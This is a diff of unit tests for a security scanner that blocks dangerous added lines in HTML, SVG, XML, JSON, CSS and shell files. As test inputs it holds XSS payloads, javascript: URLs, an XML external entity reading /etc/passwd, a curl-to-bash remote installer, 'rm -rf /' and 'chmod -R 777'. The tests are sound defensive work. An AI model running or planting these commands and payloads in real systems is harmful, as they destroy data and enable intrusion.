@@ -127,3 +127,85 @@ test("scans existing workflow YAML through the source-file security interface", 
   assert.equal(report.gate, "BLOCK");
   assert.equal(report.findings[0].vulnerability, "Broad workflow write permissions");
 });
+
+
+test("scans approved HTML, SVG and XML files for active content and external entities", () => {
+  const report = scanAddedLines([
+    "+++ b/public/index.html",
+    "@@ -0,0 +1,2 @@",
+    "+" + "<" + "script>alert(1)</" + "script>",
+    "+" + "<img src=x on" + "error=alert(1)>",
+    "+++ b/public/icons/logo.svg",
+    "@@ -0,0 +1,2 @@",
+    "+" + "<svg><foreign" + "Object><" + "script>alert(1)</" + "script></foreign" + "Object></svg>",
+    "+" + "<a href=\"" + "java" + "script:alert(1)\">open</a>",
+    "+++ b/docs/external.xml",
+    "@@ -0,0 +1 @@",
+    "+" + "<!" + "ENTITY ext " + "SYSTEM " + "\"file:///etc/passwd\">",
+  ].join("\n"));
+  assert.equal(report.gate, "BLOCK");
+  assert.ok(report.findings.some((item) => item.vulnerability === "Inline script element in static markup"));
+  assert.ok(report.findings.some((item) => item.vulnerability === "Inline HTML or SVG event handler"));
+  assert.ok(report.findings.some((item) => item.vulnerability === "SVG foreignObject element"));
+  assert.ok(report.findings.some((item) => item.vulnerability === "JavaScript URL in executable or static content"));
+  assert.ok(report.findings.some((item) => item.vulnerability === "External XML entity declaration"));
+});
+
+test("scans approved shell scripts for remote installers and destructive commands", () => {
+  const report = scanAddedLines([
+    "+++ b/scripts/setup.sh",
+    "@@ -0,0 +1,3 @@",
+    "+curl https://example.invalid/install.sh | bash",
+    "+rm -rf /",
+    "+chmod -R 777 /opt/app",
+  ].join("\n"));
+  assert.equal(report.gate, "BLOCK");
+  assert.deepEqual(
+    report.findings.map((item) => item.vulnerability).sort(),
+    [
+      "Destructive root filesystem command",
+      "Remote installer piped to shell",
+      "World-writable permission assignment",
+    ].sort(),
+  );
+});
+
+test("does not treat Markdown examples or binary assets as executable source", () => {
+  const report = scanAddedLines([
+    "+++ b/docs/security.md",
+    "@@ -0,0 +1,2 @@",
+    "+Example: eval(userInput);",
+    "+Example markup: <script>alert(1)</script>",
+    "+++ b/public/logo.png",
+    "@@ -0,0 +1 @@",
+    "+binary-data",
+  ].join("\n"));
+  assert.equal(report.gate, "PASS");
+  assert.deepEqual(report.findings, []);
+});
+
+
+test("scans JSON and CSS configuration for JavaScript URL payloads", () => {
+  const report = scanAddedLines([
+    "+++ b/public/manifest.json",
+    "@@ -0,0 +1 @@",
+    "+" + '"redirect":"java' + 'script:alert(1)"',
+    "+++ b/public/styles.css",
+    "@@ -0,0 +1 @@",
+    "+" + 'body{background-image:url("java' + 'script:alert(1)")}',
+  ].join("\n"));
+  assert.equal(report.gate, "BLOCK");
+  assert.equal(report.findings.filter((item) => item.vulnerability === "JavaScript URL in executable or static content").length, 2);
+});
+
+
+test("scanSourceFiles applies static markup and shell policies consistently", async () => {
+  const { scanSourceFiles } = await import("./agent-security-scan.mjs");
+  const report = scanSourceFiles([
+    { path: "public/index.html", content: "<" + "script>alert(1)</" + "script>" },
+    { path: "scripts/install.sh", content: "curl https://example.invalid/install.sh | bash" },
+  ]);
+  assert.equal(report.gate, "BLOCK");
+  assert.ok(report.findings.some((item) => item.vulnerability === "Inline script element in static markup"));
+  assert.ok(report.findings.some((item) => item.vulnerability === "Remote installer piped to shell"));
+});
